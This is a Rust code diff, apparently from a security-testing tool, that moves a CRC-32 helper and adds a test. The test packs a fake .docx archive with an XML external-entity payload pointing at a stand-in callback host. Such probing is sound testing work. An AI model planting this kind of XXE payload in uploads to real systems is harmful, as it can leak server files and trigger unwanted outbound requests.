@@ -5,6 +5,8 @@
 use base64::Engine as _;
 use base64::engine::general_purpose::STANDARD;
 
+use david_core::callback::crc32;
+
 use crate::tools::{FormPartInput, ZipEntryInput};
 
 const BOUNDARY: &str = "----DavidFormBoundary";
@@ -131,16 +133,6 @@ fn zip(entries: &[ZipEntryInput]) -> Result<Vec<u8>, String> {
     out.extend(at.to_le_bytes());
     out.extend(0u16.to_le_bytes());
     Ok(out)
-}
-
-fn crc32(data: &[u8]) -> u32 {
-    !data.iter().fold(!0u32, |mut c, b| {
-        c ^= u32::from(*b);
-        for _ in 0..8 {
-            c = (c >> 1) ^ (0xEDB8_8320 & (c & 1).wrapping_neg());
-        }
-        c
-    })
 }
 
 /// The `Content-Type` and body for `parts`. The same parts give the same
@@ -328,5 +320,37 @@ mod tests {
         assert!(check_typed(&form, Some(&typed.replace("\\r\\n", "\r\n"))).is_ok());
         assert!(check_typed(&form, None).is_ok());
         assert!(check_typed(&h("text/plain"), Some(typed)).is_ok());
+    }
+
+    /// A repeat puts a new callback address into an uploaded archive, which
+    /// must stay a valid archive.
+    #[test]
+    fn a_new_callback_address_leaves_an_archive_valid() {
+        let address = |c: &str| david_core::callback::Address {
+            token: c.repeat(20),
+            url: format!("http://cb.example.net/{}", c.repeat(20)),
+            host: None,
+        };
+        let (a, b) = (address("a"), address("b"));
+        let with = |x: &david_core::callback::Address| {
+            let entry = |name: &str, value: String| ZipEntryInput {
+                name: name.into(),
+                value,
+            };
+            let part = FormPartInput {
+                name: "file".into(),
+                filename: Some("a.docx".into()),
+                zip: vec![
+                    entry("one.xml", format!("<!ENTITY x SYSTEM \"{}\">", x.url)),
+                    entry("two.xml", "same".into()),
+                    entry("three.xml", x.url.clone()),
+                ],
+                ..Default::default()
+            };
+            build(&[part]).unwrap().1
+        };
+        let old = david_core::Replayable::new(vec![], Some(&with(&a)));
+        let new = a.swap_request(&b, &old).unwrap();
+        assert_eq!(new.bytes().unwrap().unwrap(), with(&b));
     }
 }
